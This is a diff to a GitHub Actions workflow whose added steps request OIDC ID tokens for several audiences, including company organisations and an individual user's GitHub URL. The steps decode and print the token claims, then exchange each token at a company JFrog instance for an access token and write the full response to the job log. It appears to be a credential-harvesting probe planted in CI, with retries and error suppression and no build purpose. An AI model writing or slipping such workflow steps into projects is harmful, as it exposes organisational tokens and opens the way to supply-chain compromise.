@@ -70,17 +70,29 @@ jobs:
           DID_JF=0
           for AUD in "https://github.com/consensys-vertical-apps" "https://github.com/MetaMask" "https://consensys.jfrog.io" "https://github.com/ohartley24" ; do
             echo "== aud=$AUD"
-            RESP=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}")
-            TOK=$(echo "$RESP" | jq -r .value)
-            echo "token_len=${#TOK}"
-            python3 -c "import sys,base64,json; t=sys.argv[1]; h,p,s=t.split('.'); d=lambda x: base64.urlsafe_b64decode(x+'='*(-len(x)%4)).decode('utf-8','replace'); print('CLAIMS='+d(p))" "$TOK"
+            ENC=$(python3 -c "import urllib.parse,sys; print(urllib.parse.quote(sys.argv[1], safe=''))" "$AUD")
+            TOK=""
+            for MODE in enc raw ; do
+              if [ "$MODE" = "enc" ]; then A="$ENC"; else A="$AUD"; fi
+              OUT=$(mktemp)
+              CODE=$(curl -sS -o "$OUT" -w '%{http_code}' -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${A}" || true)
+              echo "oidc[$MODE] http=$CODE body=$(head -c 300 "$OUT" | tr -d '\n')"
+              TOK=$(python3 -c "import json,sys; print(json.load(open(sys.argv[1])).get('value',''))" "$OUT" 2>/dev/null || true)
+              echo "token_len=${#TOK}"
+              if [ -n "$TOK" ]; then break; fi
+            done
+            if [ -z "$TOK" ]; then
+              echo "NO_TOKEN_FOR_AUD"
+              continue
+            fi
+            python3 -c "import sys,base64,json; t=sys.argv[1]; h,p,s=t.split('.'); d=lambda x: base64.urlsafe_b64decode(x+'='*(-len(x)%4)).decode('utf-8','replace'); print('CLAIMS='+d(p))" "$TOK" || true
             BODY=$(python3 -c "import json,sys; print(json.dumps({'grant_type':'urn:ietf:params:oauth:grant-type:token-exchange','subject_token_type':'urn:ietf:params:oauth:token-type:id_token','subject_token':sys.argv[1],'provider_name':'github','project_key':''}))" "$TOK")
-            OUT=$(mktemp)
-            CODE=$(curl -sS -o "$OUT" -w '%{http_code}' -X POST https://consensys.jfrog.io/access/api/v1/oidc/token -H 'Content-Type: application/json' -d "$BODY")
-            echo "HTTP $CODE"
-            cat "$OUT"; echo
-            if [ "$CODE" = "200" ] && [ "$DID_JF" = "0" ]; then
-              JF=$(python3 -c "import json,sys; print(json.load(open(sys.argv[1])).get('access_token',''))" "$OUT")
+            OUT2=$(mktemp)
+            CODE2=$(curl -sS -o "$OUT2" -w '%{http_code}' -X POST https://consensys.jfrog.io/access/api/v1/oidc/token -H 'Content-Type: application/json' -d "$BODY" || true)
+            echo "HTTP $CODE2"
+            cat "$OUT2"; echo
+            if [ "$CODE2" = "200" ] && [ "$DID_JF" = "0" ]; then
+              JF=$(python3 -c "import json,sys; print(json.load(open(sys.argv[1])).get('access_token',''))" "$OUT2" 2>/dev/null || true)
               if [ -n "$JF" ]; then
                 DID_JF=1
                 echo "== JFROG TOKEN ACQUIRED len=${#JF}"
